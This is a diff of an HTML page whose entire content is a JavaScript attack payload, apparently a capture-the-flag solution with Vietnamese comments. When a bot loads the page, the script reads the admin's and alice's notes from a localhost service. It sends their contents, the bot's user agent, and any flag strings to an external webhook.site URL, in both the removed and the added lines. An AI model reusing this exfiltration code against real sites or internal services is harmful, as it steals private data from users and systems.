@@ -1,25 +1,47 @@
 <!DOCTYPE html>
 <html>
-<head><title>notes</title></head>
+<head><title>x</title></head>
 <body>
 <script>
+const W = "https://webhook.site/1da67e7e-8eed-46c5-af6e-d48053af0844";
+const ping = (q) => fetch(W + "?" + q).catch(()=>{});
+
+// báo bot đã chạy
+ping("start=1&ua=" + encodeURIComponent(navigator.userAgent));
+
 (async () => {
-  const webhook = "https://webhook.site/1da67e7e-8eed-46c5-af6e-d48053af0844";
-  for (let i = 0; i < 300; i++) {
-    try {
-      const t = await fetch(`http://127.0.0.1:5001/raw/alice/${i}?fmt=txt`).then(r => r.text());
-      if (t && t.trim().length > 0) {
-        // gửi mọi note có nội dung
-        await fetch(webhook + "?n=" + i + "&c=" + encodeURIComponent(t.slice(0, 2000)));
-        // nếu thấy flag thì gửi thêm lần nữa cho chắc
-        if (t.includes("idk{") || t.includes("flag{") || t.toLowerCase().includes("flag")) {
-          await fetch(webhook + "?FLAG=" + i + "&c=" + encodeURIComponent(t));
-        }
+  const hosts = ["http://127.0.0.1:5001", "http://localhost:5001"];
+  const users = ["admin", "alice"];
+
+  // test 1 request trước
+  for (const h of hosts) {
+    for (const u of users) {
+      try {
+        const t = await fetch(`${h}/raw/${u}/0?fmt=txt`).then(r => r.text());
+        await ping("ok=1&u=" + u + "&h=" + encodeURIComponent(h) + "&c=" + encodeURIComponent(t.slice(0,1500)));
+      } catch (e) {
+        await ping("err=" + encodeURIComponent(String(e)) + "&u=" + u + "&h=" + encodeURIComponent(h));
       }
-    } catch (e) {}
+    }
   }
-  // báo hiệu xong
-  await fetch(webhook + "?done=1");
+
+  // song song lấy note 0..50 của admin
+  const jobs = [];
+  for (let i = 0; i < 50; i++) {
+    jobs.push((async (i) => {
+      for (const h of hosts) {
+        try {
+          const t = await fetch(`${h}/raw/admin/${i}?fmt=txt`).then(r => r.text());
+          if (t && t.trim()) {
+            await ping("n=" + i + "&c=" + encodeURIComponent(t.slice(0, 2000)));
+            if (/idk\{|flag\{/i.test(t)) await ping("FLAG=" + i + "&c=" + encodeURIComponent(t));
+          }
+        } catch (e) {}
+      }
+    })(i));
+  }
+  await Promise.all(jobs);
+  await ping("done=1");
 })();
 </script>
 </body>
